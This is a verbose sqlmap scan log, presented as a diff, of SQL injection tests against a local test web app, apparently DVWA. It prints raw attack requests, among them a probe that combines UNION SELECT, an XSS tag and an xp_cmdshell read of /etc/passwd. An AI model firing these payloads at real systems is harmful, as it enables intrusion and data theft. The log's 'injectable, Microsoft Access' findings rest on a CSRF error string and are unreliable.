@@ -1,0 +1,1835 @@
+        ___
+       __H__
+ ___ ___[(]_____ ___ ___  {1.10.8#stable}
+|_ -| . ["]     | .'| . |
+|___|_  [)]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 09:47:46 /2026-11-18/
+
+[09:47:46] [DEBUG] cleaning up configuration parameters
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[09:47:46] [DEBUG] setting the HTTP timeout
+[09:47:46] [DEBUG] setting the HTTP Cookie header
+[09:47:46] [DEBUG] setting the HTTP User-Agent header
+[09:47:46] [DEBUG] creating HTTP requests opener object
+[09:47:46] [DEBUG] initializing the knowledge base
+[09:47:46] [DEBUG] setting the HTTP Referer header to the target URL
+[1/1] URL:
+GET http://127.0.0.1:8081/vulnerabilities/sqli/?id=1&Submit=Submit
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+do you want to test this URL? [Y/n/q]
+> Y
+[09:47:46] [DEBUG] used the default behavior, running in batch mode
+[09:47:46] [INFO] testing URL 'http://127.0.0.1:8081/vulnerabilities/sqli/?id=1&Submit=Submit'
+[09:47:46] [DEBUG] provided parameter 'id' is not inside the Cookie
+[09:47:46] [INFO] using '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0947am.csv' as the CSV results file in multiple targets mode
+[09:47:46] [INFO] testing connection to the target URL
+[09:47:46] [TRAFFIC OUT] HTTP request [#1]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+got a 302 redirect to 'http://127.0.0.1:8081/vulnerabilities/sqli/index.php'. Do you want to follow? [Y/n] Y
+[09:47:46] [DEBUG] used the default behavior, running in batch mode
+[09:47:46] [DEBUG] declared web page charset 'utf-8'
+[09:47:46] [INFO] checking if the target is protected by some kind of WAF/IPS
+[09:47:46] [PAYLOAD] 5701 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert("XSS")</script>',table_name FROM information_schema.tables WHERE 2>1--/**/; EXEC xp_cmdshell('cat ../../../etc/passwd')#
+[09:47:46] [TRAFFIC OUT] HTTP request [#2]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit&Dbbk=5701%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:46] [INFO] testing if the target URL content is stable
+[09:47:46] [TRAFFIC OUT] HTTP request [#3]:
+GET /vulnerabilities/sqli/?id=1&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:46] [PAYLOAD] 1,'(,(,.")(
+[09:47:46] [TRAFFIC OUT] HTTP request [#4]:
+GET /vulnerabilities/sqli/?id=1%2C%27%28%2C%28%2C.%22%29%28&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:46] [WARNING] heuristic (basic) test shows that GET parameter 'id' might not be injectable
+[09:47:46] [PAYLOAD] 1'jZuGMu<'">)UPrEAk
+[09:47:46] [TRAFFIC OUT] HTTP request [#5]:
+GET /vulnerabilities/sqli/?id=1%27jZuGMu%3C%27%22%3E%29UPrEAk&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:46] [INFO] testing for SQL injection on GET parameter 'id'
+[09:47:46] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[09:47:46] [PAYLOAD] 1) AND 3166=7372-- TntS
+[09:47:46] [TRAFFIC OUT] HTTP request [#6]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%203166%3D7372--%20TntS&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:46] [PAYLOAD] 1) AND 3828=3828-- RpDB
+[09:47:46] [TRAFFIC OUT] HTTP request [#7]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%203828%3D3828--%20RpDB&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [PAYLOAD] 1) AND 1829=3888-- CsaI
+[09:47:47] [TRAFFIC OUT] HTTP request [#8]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%201829%3D3888--%20CsaI&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [PAYLOAD] 1) AND 1723=9805 AND (5343=5343
+[09:47:47] [TRAFFIC OUT] HTTP request [#9]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%201723%3D9805%20AND%20%285343%3D5343&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [PAYLOAD] 1) AND 3828=3828 AND (2909=2909
+[09:47:47] [TRAFFIC OUT] HTTP request [#10]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%203828%3D3828%20AND%20%282909%3D2909&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [PAYLOAD] 1) AND 5512=8457 AND (9498=9498
+[09:47:47] [TRAFFIC OUT] HTTP request [#11]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%205512%3D8457%20AND%20%289498%3D9498&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [INFO] GET parameter 'id' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string="CSRF token is incorrect")
+[09:47:47] [PAYLOAD] 1) AND (SELECT CVAR(NULL) FROM MSysAccessObjects) IS NULL AND (3293=3293
+[09:47:47] [TRAFFIC OUT] HTTP request [#12]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%20%28SELECT%20CVAR%28NULL%29%20FROM%20MSysAccessObjects%29%20IS%20NULL%20AND%20%283293%3D3293&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [PAYLOAD] 1) AND (SELECT CHR(83)&CHR(119)&CHR(87)&CHR(73) FROM MSysAccessObjects)='VZDj' AND (7038=7038
+[09:47:47] [TRAFFIC OUT] HTTP request [#13]:
+GET /vulnerabilities/sqli/?id=1%29%20AND%20%28SELECT%20CHR%2883%29%26CHR%28119%29%26CHR%2887%29%26CHR%2873%29%20FROM%20MSysAccessObjects%29%3D%27VZDj%27%20AND%20%287038%3D7038&Submit=Submit HTTP/1.1
+Cache-Control: no-cache
+Cookie: PHPSESSID=3sm5v6v40ijvtcid91hnqofmv5; security=impossible
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: http://127.0.0.1:8081/vulnerabilities/sqli/
+Host: 127.0.0.1:8081
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[09:47:47] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'Microsoft Access' 
+it looks like the back-end DBMS is 'Microsoft Access'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[09:47:47] [DEBUG] used the default behavior, running in batch mode
+for the remaining tests, do you want to include all tests for 'Microsoft Access' extending provided level (3) and risk (2) values? [Y/n] Y
+[09:47:47] [DEBUG] used the default behavior, running in batch mode
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL OR boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle OR boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'SQLite OR boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE - original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'HAVING boolean-based blind - WHERE, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries (IF)' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Oracle boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.0 (inline) error-based - Table name clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UPDATEXML)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 4.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL >= 4.1 OR error-based - WHERE or HAVING clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MySQL OR error-based - WHERE or HAVING clause (FLOOR)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'PostgreSQL OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (IN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONVERT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase AND error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Microsoft SQL Server/Sybase OR error-based - WHERE or HAVING clause (CONCAT)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (XMLType)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (UTL_INADDR.GET_HOST_ADDRESS)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle AND error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Oracle OR error-based - WHERE or HAVING clause (DBMS_UTILITY.SQLID_TO_SQLHASH)' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Firebird OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MonetDB AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'MonetDB OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Vertica AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'Vertica OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'InterSystems Cache AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'InterSystems Cache OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'CUBRID AND error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
+[09:47:47] [DEBUG] skipping test 'CUBRID OR error-based - WHERE or HAVING clause' because the heuristic tests showed that the back-end DBMS could be 'Microsoft Access'
